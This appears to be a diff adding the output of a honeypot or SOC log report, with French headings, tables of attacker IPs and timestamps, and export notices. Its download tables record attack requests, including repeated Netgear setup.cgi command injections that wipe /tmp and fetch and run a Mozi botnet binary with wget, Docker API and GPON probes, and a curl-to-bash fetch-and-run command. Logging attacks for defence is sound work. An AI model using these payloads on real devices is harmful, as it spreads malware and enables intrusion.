+│ 11 │ 81.234.0.18     │ 2026-11-07T17:31:28Z │
+│ 12 │ 62.138.8.174    │ 2026-11-10T12:07:23Z │
+│ 13 │ 95.31.104.193   │ 2026-11-08T06:57:58Z │
+│ 14 │ 163.172.71.202  │ 2026-11-05T23:39:36Z │
+╰────┴─────────────────┴──────────────────────╯
+
+--- 🔓 Téléchargements SSH (wget/curl/ftp/tftp) ---
+  1 events
+╭───┬─────────────────┬──────────────────────┬─────────────────────────────────╮
+│ # │    SourceIp     │       DateTime       │             Detail              │
+├───┼─────────────────┼──────────────────────┼─────────────────────────────────┤
+│ 0 │ 195.201.234.188 │ 2026-11-08T09:56:01Z │ sudo bash -c "$(curl -sL https: │
+│   │                 │                      │ //github.com/PasarGuard/scripts │
+│   │                 │                      │ /raw/main/pg-node.sh)" @        │
+│   │                 │                      │ install                         │
+╰───┴─────────────────┴──────────────────────┴─────────────────────────────────╯
+
+--- 🔓 Téléchargements HTTP (wget/curl/ftp/tftp) ---
+  21 events
+╭───┬────────────────┬──────────────────────┬──────────────────────────────────╮
+│ # │    SourceIp    │       DateTime       │              Detail              │
+├───┼────────────────┼──────────────────────┼──────────────────────────────────┤
+│ 0 │ 36.74.156.184  │ 2026-11-08T19:50:39Z │ /GponForm/diag_Form?images/      │
+│ 1 │ 202.47.51.241  │ 2026-11-11T16:12:15Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://202.47.51.241:48832/M │
+│   │                │                      │ ozi.m+-O+/tmp/netgear;sh+netgear │
+│   │                │                      │ &curpath=/&currentsetting.htm=1  │
+│ 2 │ 101.53.255.245 │ 2026-11-16T10:23:16Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://192.168.1.1:8088/Mozi │
+│   │                │                      │ .m+-O+/tmp/netgear;sh+netgear&cu │
+│   │                │                      │ rpath=/&currentsetting.htm=1     │
+│ 3 │ 192.155.80.102 │ 2026-11-16T14:51:58Z │ /.vscode/ftp-sync.json           │
+│ 4 │ 116.203.17.154 │ 2026-11-16T16:50:08Z │ /containers/create?name=h10-194- │
+│   │                │                      │ 199-227-87                       │
+│ 5 │ 116.203.17.154 │ 2026-11-16T16:50:08Z │ /containers/create?name=h10-194- │
+│   │                │                      │ 199-227-87                       │
+│ 6 │ 140.238.153.39 │ 2026-11-19T01:07:10Z │ /v1.41/containers/create         │
+│ 7 │ 140.238.153.39 │ 2026-11-20T15:35:56Z │ /v1.41/containers/create         │
+│ 8 │ 103.99.197.102 │ 2026-11-21T04:59:54Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://103.99.197.102:46160/ │
+│   │                │                      │ Mozi.m+-O+/tmp/netgear;sh+netgea │
+│   │                │                      │ r&curpath=/&currentsetting.htm=1 │
+│ 9 │ 202.163.68.155 │ 2026-11-21T12:36:28Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://202.163.68.155:40172/ │
+│   │                │                      │ Mozi.m+-O+/tmp/netgear;sh+netgea │
+│   │                │                      │ r&curpath=/&currentsetting.htm=1 │
+╰───┴────────────────┴──────────────────────┴──────────────────────────────────╯
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  ✅ Export JSON SOC : json/soc_export.json
+  ✅ Payloads décodés : json/decoded.json
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
